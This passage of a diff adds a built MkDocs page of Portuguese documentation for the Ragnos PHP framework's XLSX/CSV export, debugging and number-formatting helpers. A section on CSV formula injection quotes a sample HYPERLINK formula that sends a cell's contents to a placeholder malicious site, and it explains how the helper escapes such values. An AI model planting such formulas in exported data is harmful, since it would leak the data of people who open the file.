+<div class="highlight"><pre><span></span><code><a id="__codelineno-10-1" name="__codelineno-10-1" href="#__codelineno-10-1"></a><span class="x">helper('Ragnos\Helpers\xlsxfiles_helper');</span>
+<a id="__codelineno-10-2" name="__codelineno-10-2" href="#__codelineno-10-2"></a>
+<a id="__codelineno-10-3" name="__codelineno-10-3" href="#__codelineno-10-3"></a><span class="x">$dados = [</span>
+<a id="__codelineno-10-4" name="__codelineno-10-4" href="#__codelineno-10-4"></a><span class="x">    ['id' =&gt; 101, 'produto' =&gt; 'Monitor 4K', 'preco' =&gt; 450.00, 'estoque' =&gt; 12, 'codigo' =&gt; '00123'],</span>
+<a id="__codelineno-10-5" name="__codelineno-10-5" href="#__codelineno-10-5"></a><span class="x">    ['id' =&gt; 102, 'produto' =&gt; 'Teclado mecânico', 'preco' =&gt; 95.50, 'estoque' =&gt; 30, 'codigo' =&gt; '00456'],</span>
+<a id="__codelineno-10-6" name="__codelineno-10-6" href="#__codelineno-10-6"></a><span class="x">];</span>
+<a id="__codelineno-10-7" name="__codelineno-10-7" href="#__codelineno-10-7"></a>
+<a id="__codelineno-10-8" name="__codelineno-10-8" href="#__codelineno-10-8"></a><span class="x">$caminho = WRITEPATH . 'uploads/relatorios/estoque_' . date('Ymd_His') . '.xlsx';</span>
+<a id="__codelineno-10-9" name="__codelineno-10-9" href="#__codelineno-10-9"></a>
+<a id="__codelineno-10-10" name="__codelineno-10-10" href="#__codelineno-10-10"></a><span class="x">// Passar download = false salva o arquivo no caminho indicado</span>
+<a id="__codelineno-10-11" name="__codelineno-10-11" href="#__codelineno-10-11"></a><span class="x">if (arrayToXLSXFile($dados, $caminho, false, 'Estoque')) {</span>
+<a id="__codelineno-10-12" name="__codelineno-10-12" href="#__codelineno-10-12"></a><span class="x">    log_message('info', 'Arquivo gerado com sucesso em: ' . $caminho);</span>
+<a id="__codelineno-10-13" name="__codelineno-10-13" href="#__codelineno-10-13"></a><span class="x">}</span>
+</code></pre></div>
+<h5 id="3-opcoes-avancadas-de-estilos-e-filtros">3. Opções avançadas de estilos e filtros</h5>
+<div class="highlight"><pre><span></span><code><a id="__codelineno-11-1" name="__codelineno-11-1" href="#__codelineno-11-1"></a><span class="x">helper('Ragnos\Helpers\xlsxfiles_helper');</span>
+<a id="__codelineno-11-2" name="__codelineno-11-2" href="#__codelineno-11-2"></a>
+<a id="__codelineno-11-3" name="__codelineno-11-3" href="#__codelineno-11-3"></a><span class="x">$clientes = [</span>
+<a id="__codelineno-11-4" name="__codelineno-11-4" href="#__codelineno-11-4"></a><span class="x">    ['id' =&gt; 1, 'nome' =&gt; 'Acme Corp', 'saldo' =&gt; 15200.75, 'ativo' =&gt; true],</span>
+<a id="__codelineno-11-5" name="__codelineno-11-5" href="#__codelineno-11-5"></a><span class="x">    ['id' =&gt; 2, 'nome' =&gt; 'Globex Ltd', 'saldo' =&gt; -350.00, 'ativo' =&gt; false],</span>
+<a id="__codelineno-11-6" name="__codelineno-11-6" href="#__codelineno-11-6"></a><span class="x">];</span>
+<a id="__codelineno-11-7" name="__codelineno-11-7" href="#__codelineno-11-7"></a>
+<a id="__codelineno-11-8" name="__codelineno-11-8" href="#__codelineno-11-8"></a><span class="x">arrayToXLSXFile($clientes, 'clientes_vip.xlsx', true, 'Clientes VIP', [</span>
+<a id="__codelineno-11-9" name="__codelineno-11-9" href="#__codelineno-11-9"></a><span class="x">    'header_bg'     =&gt; '107C41', // Verde no estilo do Excel</span>
+<a id="__codelineno-11-10" name="__codelineno-11-10" href="#__codelineno-11-10"></a><span class="x">    'header_color'  =&gt; 'FFFFFF', // Texto branco</span>
+<a id="__codelineno-11-11" name="__codelineno-11-11" href="#__codelineno-11-11"></a><span class="x">    'auto_filter'   =&gt; true,     // Listas de filtro automáticas</span>
+<a id="__codelineno-11-12" name="__codelineno-11-12" href="#__codelineno-11-12"></a><span class="x">    'freeze_header' =&gt; true,     // Linha de cabeçalho fixa</span>
+<a id="__codelineno-11-13" name="__codelineno-11-13" href="#__codelineno-11-13"></a><span class="x">    'custom_widths' =&gt; ['A' =&gt; 10, 'B' =&gt; 35, 'C' =&gt; 18, 'D' =&gt; 12]</span>
+<a id="__codelineno-11-14" name="__codelineno-11-14" href="#__codelineno-11-14"></a><span class="x">]);</span>
+</code></pre></div>
+<hr />
+<h3 id="htmltoxlsxfile-htmltoexcelfile"><code>htmlToXLSXFile()</code> / <code>htmlToExcelFile()</code></h3>
+<p>Converte conteúdo HTML (tabelas simples ou relatórios complexos do Ragnos com títulos, filtros ativos, data/hora, grupos de quebra de controle, subtotais e resumo geral) em um arquivo nativo do Microsoft Excel (<code>.xlsx</code>) sem precisar de bibliotecas externas ou dependências como o PhpSpreadsheet.</p>
+<p>Os números, os valores com símbolo (<code>$1,234.50</code>), as porcentagens (<code>39.06 %</code>) e as datas (<code>DD/MM/AAAA</code> ou <code>AAAA-MM-DD</code>, com hora opcional) chegam ao Excel como números e datas, com a mesma aparência. Ficam como texto as colunas com datas que começam pelo mês (<code>12/25/2024</code>) e os números com mais de 15 dígitos, que o Excel não guarda completos.</p>
+<p>Preserva fielmente a hierarquia visual do relatório, ajusta as larguras das colunas automaticamente para evitar textos cortados e aplica uma paleta de estilos executiva, com cores diferenciadas para cabeçalhos, grupos, subtotais e totais gerais.</p>
+<div class="highlight"><pre><span></span><code><a id="__codelineno-12-1" name="__codelineno-12-1" href="#__codelineno-12-1"></a><span class="x">function htmlToXLSXFile(</span>
+<a id="__codelineno-12-2" name="__codelineno-12-2" href="#__codelineno-12-2"></a><span class="x">    string $html,</span>
+<a id="__codelineno-12-3" name="__codelineno-12-3" href="#__codelineno-12-3"></a><span class="x">    string $fileName = 'reporte.xlsx',</span>
+<a id="__codelineno-12-4" name="__codelineno-12-4" href="#__codelineno-12-4"></a><span class="x">    bool $download = true,</span>
+<a id="__codelineno-12-5" name="__codelineno-12-5" href="#__codelineno-12-5"></a><span class="x">    string $sheetName = 'Reporte',</span>
+<a id="__codelineno-12-6" name="__codelineno-12-6" href="#__codelineno-12-6"></a><span class="x">    array $options = []</span>
+<a id="__codelineno-12-7" name="__codelineno-12-7" href="#__codelineno-12-7"></a><span class="x">): bool</span>
+</code></pre></div>
+<h4 id="parametros_2">Parâmetros</h4>
+<table>
+<thead>
+<tr>
+<th style="text-align: left;">Parâmetro</th>
+<th style="text-align: left;">Tipo</th>
+<th style="text-align: left;">Descrição</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td style="text-align: left;"><code>$html</code></td>
+<td style="text-align: left;"><code>string</code></td>
+<td style="text-align: left;">Conteúdo HTML a converter (pode ser uma tabela <code>&lt;table&gt;</code> ou o HTML completo de um relatório <code>#imprimible</code>).</td>
+</tr>
+<tr>
+<td style="text-align: left;"><code>$fileName</code></td>
+<td style="text-align: left;"><code>string</code></td>
+<td style="text-align: left;">Nome do arquivo ou caminho de destino (padrão: <code>'reporte.xlsx'</code>). Se não inclui <code>.xlsx</code>, é acrescentado automaticamente.</td>
+</tr>
+<tr>
+<td style="text-align: left;"><code>$download</code></td>
+<td style="text-align: left;"><code>bool</code></td>
+<td style="text-align: left;">Se é <code>true</code>, envia os cabeçalhos HTTP para download direto no navegador. Se é <code>false</code>, salva o arquivo em disco.</td>
+</tr>
+<tr>
+<td style="text-align: left;"><code>$sheetName</code></td>
+<td style="text-align: left;"><code>string</code></td>
+<td style="text-align: left;">Nome da aba da planilha (padrão: <code>'Reporte'</code>).</td>
+</tr>
+<tr>
+<td style="text-align: left;"><code>$options</code></td>
+<td style="text-align: left;"><code>array</code></td>
+<td style="text-align: left;">(Opcional) Opções avançadas de personalização de estilos.</td>
+</tr>
+</tbody>
+</table>
+<h4 id="opcoes-de-personalizacao-options_1">Opções de personalização (<code>$options</code>)</h4>
+<table>
+<thead>
+<tr>
+<th style="text-align: left;">Opção</th>
+<th style="text-align: left;">Tipo</th>
+<th style="text-align: left;">Padrão</th>
+<th style="text-align: left;">Descrição</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td style="text-align: left;"><code>'header_bg'</code></td>
+<td style="text-align: left;"><code>string</code></td>
+<td style="text-align: left;"><code>'1F4E79'</code></td>
+<td style="text-align: left;">Cor HEX de fundo para os cabeçalhos das colunas nas tabelas (azul corporativo por padrão).</td>
+</tr>
+<tr>
+<td style="text-align: left;"><code>'header_color'</code></td>
+<td style="text-align: left;"><code>string</code></td>
+<td style="text-align: left;"><code>'FFFFFF'</code></td>
+<td style="text-align: left;">Cor HEX do texto dos cabeçalhos das colunas.</td>
+</tr>
+<tr>
+<td style="text-align: left;"><code>'title_color'</code></td>
+<td style="text-align: left;"><code>string</code></td>
+<td style="text-align: left;"><code>'1F4E79'</code></td>
+<td style="text-align: left;">Cor HEX usada no título principal do relatório e nas bordas do resumo geral.</td>
+</tr>
+<tr>
+<td style="text-align: left;"><code>'group_bg'</code></td>
+<td style="text-align: left;"><code>string</code></td>
+<td style="text-align: left;"><code>'E9EEF4'</code></td>
+<td style="text-align: left;">Cor HEX de fundo para as linhas de cabeçalho de grupo (quebra de controle).</td>
+</tr>
+<tr>
+<td style="text-align: left;"><code>'subtotal_bg'</code></td>
+<td style="text-align: left;"><code>string</code></td>
+<td style="text-align: left;"><code>'F2F4F7'</code></td>
+<td style="text-align: left;">Cor HEX de fundo para as linhas de subtotais.</td>
+</tr>
+<tr>
+<td style="text-align: left;"><code>'grand_bg'</code></td>
+<td style="text-align: left;"><code>string</code></td>
+<td style="text-align: left;"><code>'D9E1F2'</code></td>
+<td style="text-align: left;">Cor HEX de fundo para a linha do resumo geral (total geral).</td>
+</tr>
+<tr>
+<td style="text-align: left;"><code>'font_name'</code></td>
+<td style="text-align: left;"><code>string</code></td>
+<td style="text-align: left;"><code>'Calibri'</code></td>
+<td style="text-align: left;">Nome da fonte tipográfica.</td>
+</tr>
+<tr>
+<td style="text-align: left;"><code>'font_size'</code></td>
+<td style="text-align: left;"><code>int</code></td>
+<td style="text-align: left;"><code>11</code></td>
+<td style="text-align: left;">Tamanho base da fonte.</td>
+</tr>
+<tr>
+<td style="text-align: left;"><code>'auto_width'</code></td>
+<td style="text-align: left;"><code>bool</code></td>
+<td style="text-align: left;"><code>true</code></td>
+<td style="text-align: left;">Ajustar automaticamente a largura das colunas de acordo com o conteúdo.</td>
+</tr>
+<tr>
+<td style="text-align: left;"><code>'locale'</code></td>
+<td style="text-align: left;"><code>string</code></td>
+<td style="text-align: left;"><code>RagnosConfig::$locale</code></td>
+<td style="text-align: left;">Locale para ler os números da tabela: com <code>pt_BR</code> ou <code>es_ES</code>, <code>40.867</code> é exportado como o número 40867 e <code>1.234,5</code> como 1234,5.</td>
+</tr>
+</tbody>
+</table>
+<h4 id="exemplos-de-uso_1">Exemplos de uso</h4>
+<h5 id="1-exportar-diretamente-um-relatorio-rsimplelevelreport">1. Exportar diretamente um relatório RSimpleLevelReport</h5>
+<div class="highlight"><pre><span></span><code><a id="__codelineno-13-1" name="__codelineno-13-1" href="#__codelineno-13-1"></a><span class="x">helper('Ragnos\Helpers\xlsxfiles_helper');</span>
+<a id="__codelineno-13-2" name="__codelineno-13-2" href="#__codelineno-13-2"></a>
+<a id="__codelineno-13-3" name="__codelineno-13-3" href="#__codelineno-13-3"></a><span class="x">$relatorio = new \Ragnos\Controllers\RSimpleLevelReport();</span>
+<a id="__codelineno-13-4" name="__codelineno-13-4" href="#__codelineno-13-4"></a><span class="x">$relatorio-&gt;quickSetup('Melhores empregados', $dados, ['employeeNumber', 'Empleado', 'TotalVentasTrimestre'], ['Oficina' =&gt; ['label' =&gt; 'Escritório']]);</span>
+<a id="__codelineno-13-5" name="__codelineno-13-5" href="#__codelineno-13-5"></a>
+<a id="__codelineno-13-6" name="__codelineno-13-6" href="#__codelineno-13-6"></a><span class="x">// Gerar o HTML do relatório e convertê-lo em um arquivo .xlsx real</span>
+<a id="__codelineno-13-7" name="__codelineno-13-7" href="#__codelineno-13-7"></a><span class="x">$html = $relatorio-&gt;generate();</span>
+<a id="__codelineno-13-8" name="__codelineno-13-8" href="#__codelineno-13-8"></a><span class="x">htmlToXLSXFile($html, 'melhores_empregados.xlsx');</span>
+</code></pre></div>
+<h5 id="2-exportacao-nativa-a-partir-da-instancia-de-rsimplelevelreport">2. Exportação nativa a partir da instância de RSimpleLevelReport</h5>
+<p>O objeto <code>RSimpleLevelReport</code> inclui o método direto <code>exportToXLSX()</code>:
+<div class="highlight"><pre><span></span><code><a id="__codelineno-14-1" name="__codelineno-14-1" href="#__codelineno-14-1"></a><span class="x">$relatorio = new \Ragnos\Controllers\RSimpleLevelReport();</span>
+<a id="__codelineno-14-2" name="__codelineno-14-2" href="#__codelineno-14-2"></a><span class="x">$relatorio-&gt;quickSetup('Margem por linha', $dados, ['productLine', 'MargenTotal']);</span>
+<a id="__codelineno-14-3" name="__codelineno-14-3" href="#__codelineno-14-3"></a>
+<a id="__codelineno-14-4" name="__codelineno-14-4" href="#__codelineno-14-4"></a><span class="x">// Download direto no navegador</span>
+<a id="__codelineno-14-5" name="__codelineno-14-5" href="#__codelineno-14-5"></a><span class="x">$relatorio-&gt;exportToXLSX('margem_por_linha.xlsx');</span>
+<a id="__codelineno-14-6" name="__codelineno-14-6" href="#__codelineno-14-6"></a>
+<a id="__codelineno-14-7" name="__codelineno-14-7" href="#__codelineno-14-7"></a><span class="x">// Ou salvar no servidor</span>
+<a id="__codelineno-14-8" name="__codelineno-14-8" href="#__codelineno-14-8"></a><span class="x">$relatorio-&gt;exportToXLSX(WRITEPATH . 'relatorios/margem.xlsx', false);</span>
+</code></pre></div></p>
+<h5 id="3-download-direto-por-parametro-get">3. Download direto por parâmetro GET</h5>
+<p>Qualquer controlador que use <code>$relatorio-&gt;render()</code> baixa o <code>.xlsx</code> se a URL leva <code>?export=xlsx</code>, também se insere o relatório em uma view:
+<div class="highlight"><pre><span></span><code><a id="__codelineno-15-1" name="__codelineno-15-1" href="#__codelineno-15-1"></a>http://localhost/ragnos/public/index.php/tienda/reportes/mejoresempleados?export=xlsx
+</code></pre></div>
+A requisição termina em <code>render()</code>: o código que vier depois não é executado no download.</p>
+<h3 id="buildzippackage"><code>buildZipPackage()</code></h3>
+<p>Empacota uma coleção de arquivos ou conteúdos em um arquivo ZIP/XLSX padrão. Usa a extensão nativa <code>\ZipArchive</code> se está disponível no PHP; caso contrário, passa de forma transparente para um empacotador ZIP nativo escrito em PHP puro (aproveitando <code>gzdeflate</code> da extensão <code>zlib</code> incorporada no PHP). Assim, a geração de planilhas <code>.xlsx</code> funciona com ou sem a extensão compilada <code>php-zip</code>.</p>
+<div class="highlight"><pre><span></span><code><a id="__codelineno-16-1" name="__codelineno-16-1" href="#__codelineno-16-1"></a><span class="x">function buildZipPackage(string $outputPath, array $entries): bool</span>
+</code></pre></div>
+<h4 id="parametros_3">Parâmetros</h4>
+<table>
+<thead>
+<tr>
+<th style="text-align: left;">Parâmetro</th>
+<th style="text-align: left;">Tipo</th>
+<th style="text-align: left;">Descrição</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td style="text-align: left;"><code>$outputPath</code></td>
+<td style="text-align: left;"><code>string</code></td>
+<td style="text-align: left;">Caminho completo do arquivo <code>.zip</code> ou <code>.xlsx</code> a criar.</td>
+</tr>
+<tr>
+<td style="text-align: left;"><code>$entries</code></td>
+<td style="text-align: left;"><code>array</code></td>
+<td style="text-align: left;">Array associativo <code>['caminho/interno' =&gt; ['type' =&gt; 'string'\|'file', 'content' =&gt; ...]]</code>.</td>
+</tr>
+</tbody>
+</table>
+<h3 id="arraytocsvfile"><code>arrayToCSVFile()</code></h3>
+<p>Converte um array associativo em um arquivo <code>.csv</code> padrão compatível com Excel e UTF-8 (com BOM incluído, para compatibilidade com caracteres especiais e acentos).</p>
+<div class="highlight"><pre><span></span><code><a id="__codelineno-17-1" name="__codelineno-17-1" href="#__codelineno-17-1"></a><span class="x">function arrayToCSVFile(</span>
+<a id="__codelineno-17-2" name="__codelineno-17-2" href="#__codelineno-17-2"></a><span class="x">    array $results,</span>
+<a id="__codelineno-17-3" name="__codelineno-17-3" href="#__codelineno-17-3"></a><span class="x">    $fileName = 'temp.csv',</span>
+<a id="__codelineno-17-4" name="__codelineno-17-4" href="#__codelineno-17-4"></a><span class="x">    $download = true,</span>
+<a id="__codelineno-17-5" name="__codelineno-17-5" href="#__codelineno-17-5"></a><span class="x">    $delimiter = ',',</span>
+<a id="__codelineno-17-6" name="__codelineno-17-6" href="#__codelineno-17-6"></a><span class="x">    $enclosure = '"',</span>
+<a id="__codelineno-17-7" name="__codelineno-17-7" href="#__codelineno-17-7"></a><span class="x">    $escape = '',</span>
+<a id="__codelineno-17-8" name="__codelineno-17-8" href="#__codelineno-17-8"></a><span class="x">    bool $escapeFormulas = true</span>
+<a id="__codelineno-17-9" name="__codelineno-17-9" href="#__codelineno-17-9"></a><span class="x">): bool</span>
+</code></pre></div>
+<h4 id="parametros_4">Parâmetros</h4>
+<table>
+<thead>
+<tr>
+<th style="text-align: left;">Parâmetro</th>
+<th style="text-align: left;">Tipo</th>
+<th style="text-align: left;">Descrição</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td style="text-align: left;"><code>$results</code></td>
+<td style="text-align: left;"><code>array</code></td>
+<td style="text-align: left;">Array de dados associativos a exportar.</td>
+</tr>
+<tr>
+<td style="text-align: left;"><code>$fileName</code></td>
+<td style="text-align: left;"><code>string</code></td>
+<td style="text-align: left;">Nome do arquivo ou caminho de saída (padrão: <code>'temp.csv'</code>).</td>
+</tr>
+<tr>
+<td style="text-align: left;"><code>$download</code></td>
+<td style="text-align: left;"><code>bool</code></td>
+<td style="text-align: left;"><code>true</code> para baixar no navegador, <code>false</code> para salvar no disco do servidor.</td>
+</tr>
+<tr>
+<td style="text-align: left;"><code>$delimiter</code></td>
+<td style="text-align: left;"><code>string</code></td>
+<td style="text-align: left;">Caractere delimitador de campos (padrão: <code>','</code>).</td>
+</tr>
+<tr>
+<td style="text-align: left;"><code>$enclosure</code></td>
+<td style="text-align: left;"><code>string</code></td>
+<td style="text-align: left;">Caractere delimitador de texto (padrão: <code>'"'</code>).</td>
+</tr>
+<tr>
+<td style="text-align: left;"><code>$escape</code></td>
+<td style="text-align: left;"><code>string</code></td>
+<td style="text-align: left;">Caractere de escape (padrão: nenhum, como no padrão RFC 4180).</td>
+</tr>
+<tr>
+<td style="text-align: left;"><code>$escapeFormulas</code></td>
+<td style="text-align: left;"><code>bool</code></td>
+<td style="text-align: left;"><code>true</code> (padrão) neutraliza os textos que uma planilha executaria como fórmula.</td>
+</tr>
+</tbody>
+</table>
+<h4 id="exemplo-de-uso_1">Exemplo de uso</h4>
+<div class="highlight"><pre><span></span><code><a id="__codelineno-18-1" name="__codelineno-18-1" href="#__codelineno-18-1"></a><span class="x">helper('Ragnos\Helpers\csvfiles_helper');</span>
+<a id="__codelineno-18-2" name="__codelineno-18-2" href="#__codelineno-18-2"></a>
+<a id="__codelineno-18-3" name="__codelineno-18-3" href="#__codelineno-18-3"></a><span class="x">$produtos = [</span>
+<a id="__codelineno-18-4" name="__codelineno-18-4" href="#__codelineno-18-4"></a><span class="x">    ['id' =&gt; 1, 'nome' =&gt; 'Notebook Gamer', 'preco' =&gt; 1200.00],</span>
+<a id="__codelineno-18-5" name="__codelineno-18-5" href="#__codelineno-18-5"></a><span class="x">    ['id' =&gt; 2, 'nome' =&gt; 'Mouse USB', 'preco' =&gt; 25.50],</span>
+<a id="__codelineno-18-6" name="__codelineno-18-6" href="#__codelineno-18-6"></a><span class="x">];</span>
+<a id="__codelineno-18-7" name="__codelineno-18-7" href="#__codelineno-18-7"></a>
+<a id="__codelineno-18-8" name="__codelineno-18-8" href="#__codelineno-18-8"></a><span class="x">// Download direto em formato CSV compatível com Excel</span>
+<a id="__codelineno-18-9" name="__codelineno-18-9" href="#__codelineno-18-9"></a><span class="x">arrayToCSVFile($produtos, 'catalogo_produtos.csv');</span>
+</code></pre></div>
+<h4 id="formulas-escondidas-nos-dados">Fórmulas escondidas nos dados</h4>
+<p>Um CSV não distingue um texto de uma fórmula. Se alguém salva <code>=HYPERLINK("http://site-malicioso/?d="&amp;A2,"Ver")</code> em um campo de texto, a fórmula é ativada no computador de quem exporta e abre o arquivo. Por isso <code>arrayToCSVFile()</code> põe um apóstrofo antes dos textos que começam com <code>=</code>, <code>+</code>, <code>-</code> ou <code>@</code>: o Excel os mostra como texto, com o apóstrofo à vista. Os números, valores e telefones com sinal (<code>-5.20</code>, <code>+55 11 91234</code>) não mudam.</p>
+<ul>
+<li>Se o arquivo será lido por um programa e não por uma pessoa, desative isso com <code>escapeFormulas: false</code> para que os textos saiam idênticos.</li>
+<li>Se você monta um CSV por conta própria, use <code>csvSafeCell($valor)</code> em cada célula.</li>
+<li>Os arquivos <code>.xlsx</code> (<code>arrayToXLSXFile()</code>, <code>htmlToXLSXFile()</code> e os botões de exportar) não têm esse problema: cada texto é escrito marcado como texto e nunca como fórmula.</li>
+</ul>
+<hr />
+<h2 id="depuracao-e-diagnostico">Depuração e diagnóstico</h2>
+<h3 id="dbgconsola"><code>dbgConsola()</code></h3>
+<p>Envia dados do PHP diretamente ao console do navegador do desenvolvedor. Usa <code>console.log</code> por injeção de script. <strong>Só funciona em ambiente de desenvolvimento (<code>development</code>).</strong></p>
+<div class="highlight"><pre><span></span><code><a id="__codelineno-19-1" name="__codelineno-19-1" href="#__codelineno-19-1"></a><span class="x">function dbgConsola($data, string $label = 'dbgConsola')</span>
+</code></pre></div>
+<h4 id="exemplo_1">Exemplo</h4>
+<div class="highlight"><pre><span></span><code><a id="__codelineno-20-1" name="__codelineno-20-1" href="#__codelineno-20-1"></a><span class="x">$usuarios = $model-&gt;findAll();</span>
+<a id="__codelineno-20-2" name="__codelineno-20-2" href="#__codelineno-20-2"></a><span class="x">dbgConsola($usuarios, 'Lista de usuários');</span>
+<a id="__codelineno-20-3" name="__codelineno-20-3" href="#__codelineno-20-3"></a><span class="x">// Veja o console do Chrome/Firefox (F12)</span>
+</code></pre></div>
+<h3 id="dbgdie"><code>dbgDie()</code></h3>
+<p>Interrompe a execução do script e devolve os dados fornecidos em formato JSON. É perfeito para depurar chamadas de API ou AJAX.</p>
+<div class="highlight"><pre><span></span><code><a id="__codelineno-21-1" name="__codelineno-21-1" href="#__codelineno-21-1"></a><span class="x">function dbgDie($data, int $statusCode = 200): never</span>
+</code></pre></div>
+<hr />
+<h2 id="formato-e-ui">Formato e UI</h2>
+<h3 id="currency"><code>currency()</code></h3>
+<p>Formata números como moeda com o locale e a moeda de <code>RagnosConfig</code> (<code>$locale</code> e <code>$currency</code>), igual a <code>moneyFormat()</code>. Você pode passar outro locale ou outra moeda em cada chamada.</p>
+<div class="highlight"><pre><span></span><code><a id="__codelineno-22-1" name="__codelineno-22-1" href="#__codelineno-22-1"></a><span class="x">function currency(float|int $number, bool $includeSymbol = true, ?string $locale = null, ?string $currencyCode = null): string</span>
+</code></pre></div>
+<h4 id="exemplo_2">Exemplo</h4>
+<div class="highlight"><pre><span></span><code><a id="__codelineno-23-1" name="__codelineno-23-1" href="#__codelineno-23-1"></a><span class="x">echo currency(1500.50);                    // "R$ 1.500,50" com pt_BR/BRL; "$1,500.50" com es_MX/USD</span>
+<a id="__codelineno-23-2" name="__codelineno-23-2" href="#__codelineno-23-2"></a><span class="x">echo currency(1500.50, false);             // "1.500,50" ou "1,500.50", sem símbolo</span>
+<a id="__codelineno-23-3" name="__codelineno-23-3" href="#__codelineno-23-3"></a><span class="x">echo currency(1500.50, true, 'es_ES', 'EUR'); // "1500,50 €"</span>
+</code></pre></div>
+<h3 id="decimalformat-percentformat"><code>decimalFormat()</code> / <code>percentFormat()</code></h3>
+<p>Formatam números e porcentagens com os separadores do locale de <code>RagnosConfig</code> (ou o que você passar). <code>percentFormat()</code> recebe a porcentagem já expressa em pontos.</p>
+<div class="highlight"><pre><span></span><code><a id="__codelineno-24-1" name="__codelineno-24-1" href="#__codelineno-24-1"></a><span class="x">function decimalFormat(float|int|string $num, int $decimals = 2, ?string $locale = null): string</span>
+<a id="__codelineno-24-2" name="__codelineno-24-2" href="#__codelineno-24-2"></a><span class="x">function percentFormat(float|int|string $num, int $decimals = 2, ?string $locale = null): string</span>
+</code></pre></div>
+<div class="highlight"><pre><span></span><code><a id="__codelineno-25-1" name="__codelineno-25-1" href="#__codelineno-25-1"></a><span class="x">echo decimalFormat(1234.5);  // "1.234,50" com pt_BR; "1,234.50" com es_MX</span>
+<a id="__codelineno-25-2" name="__codelineno-25-2" href="#__codelineno-25-2"></a><span class="x">echo percentFormat(39.234);  // "39,23 %" com pt_BR; "39.23 %" com es_MX</span>
+</code></pre></div>
+<p>Os relatórios (<code>RSimpleLevelReport</code>) aceitam também o formato <code>'percent'</code> em <code>setFieldFormats()</code>.</p>
+<h3 id="moneytonumber"><code>moneyToNumber()</code></h3>
+<p>Converte em número um valor escrito pelo usuário (<code>"R$ 1.234,56"</code>, <code>"$1,234.56"</code>, <code>"1.500"</code>). Quando o texto é ambíguo porque só tem um tipo de separador, decide com o separador decimal do locale: com <code>pt_BR</code> <code>"1.500"</code> é 1500 e <code>"1,5"</code> é 1,5; com <code>es_MX</code> <code>"1,500"</code> é 1500 e <code>"1.5"</code> é 1,5. O JavaScript (<code>Ragnos.DOM.moneyToNumber</code>) segue a mesma regra com <code>RagnosConfig.locale</code>.</p>
+<div class="highlight"><pre><span></span><code><a id="__codelineno-26-1" name="__codelineno-26-1" href="#__codelineno-26-1"></a><span class="x">function moneyToNumber(string $amt, ?string $locale = null): float</span>
+</code></pre></div>
+<h3 id="returnasjson"><code>returnAsJSON()</code></h3>
+<p>Padroniza as respostas JSON da sua API ou dos controladores AJAX. Trata automaticamente os cabeçalhos HTTP e a codificação UTF-8.</p>
+<div class="highlight"><pre><span></span><code><a id="__codelineno-27-1" name="__codelineno-27-1" href="#__codelineno-27-1"></a><span class="x">function returnAsJSON($data, $statusCode = 200)</span>
+</code></pre></div>
+<h4 id="exemplo_3">Exemplo</h4>
+<div class="highlight"><pre><span></span><code><a id="__codelineno-28-1" name="__codelineno-28-1" href="#__codelineno-28-1"></a><span class="x">if (!$usuario) {</span>
+<a id="__codelineno-28-2" name="__codelineno-28-2" href="#__codelineno-28-2"></a><span class="x">    returnAsJSON(['error' =&gt; 'Usuário não encontrado'], 404);</span>
+<a id="__codelineno-28-3" name="__codelineno-28-3" href="#__codelineno-28-3"></a><span class="x">}</span>
+<a id="__codelineno-28-4" name="__codelineno-28-4" href="#__codelineno-28-4"></a><span class="x">returnAsJSON($usuario);</span>
+</code></pre></div></div>
+            </div>
+        </div>
+
+        <footer class="col-md-12">
+            <hr>
+            <p>Documentação construída com <a href="https://www.mkdocs.org/">MkDocs</a>.</p>
+        </footer>
+        <script src="../../../js/bootstrap.bundle.min.js"></script>
+        <script>
+            var base_url = "../../..",
+                shortcuts = {"help": 191, "next": 78, "previous": 80, "search": 83};
+        </script>
+        <script src="../../../js/base.js"></script>
+        <script src="../../../back_particles.js"></script>
+        <script src="../../../search/main.js"></script>
+
+        <div class="modal" id="mkdocs_search_modal" tabindex="-1" role="dialog" aria-labelledby="searchModalLabel" aria-hidden="true">
+    <div class="modal-dialog modal-lg">
+        <div class="modal-content">
+            <div class="modal-header">
+                <h4 class="modal-title" id="searchModalLabel">Buscar</h4>
+                <button type="button" class="btn-close" data-bs-dismiss="modal" aria-label="Fechar"></button>
+            </div>
+            <div class="modal-body">
+                <p>A partir daqui você pode buscar pelo documento. Digite os termos de pesquisa abaixo.</p>
+                <form>
+                    <div class="form-group">
+                        <input type="search" class="form-control" placeholder="Buscando..." id="mkdocs-search-query" title="Digite o termo a ser buscado aqui">
+                    </div>
+                </form>
+                <div id="mkdocs-search-results" data-no-results-text="Não foram encontrados resultados"></div>
+            </div>
+            <div class="modal-footer">
+            </div>
+        </div>
+    </div>
+</div><div class="modal" id="mkdocs_keyboard_modal" tabindex="-1" role="dialog" aria-labelledby="keyboardModalLabel" aria-hidden="true">
+    <div class="modal-dialog">
+        <div class="modal-content">
+            <div class="modal-header">
+                <h4 class="modal-title" id="keyboardModalLabel">Atalhos de teclado</h4>
+                <button type="button" class="btn-close" data-bs-dismiss="modal" aria-label="Fechar"></button>
+            </div>
+            <div class="modal-body">
+              <table class="table">
+                <thead>
+                  <tr>
+                    <th style="width: 20%;">Teclas</th>
+                    <th>Ação</th>
+                  </tr>
+                </thead>
+                <tbody>
+                  <tr>
+                    <td class="help shortcut"><kbd>?</kbd></td>
+                    <td>Abrir esta ajuda</td>
+                  </tr>
+                  <tr>
+                    <td class="next shortcut"><kbd>n</kbd></td>
+                    <td>Próxima página</td>
+                  </tr>
+                  <tr>
+                    <td class="prev shortcut"><kbd>p</kbd></td>
+                    <td>Página anterior</td>
+                  </tr>
+                  <tr>
+                    <td class="search shortcut"><kbd>s</kbd></td>
+                    <td>Buscar</td>
+                  </tr>
+                </tbody>
+              </table>
+            </div>
+            <div class="modal-footer">
+            </div>
+        </div>
+    </div>
+</div>
+
+    </body>
+</html>
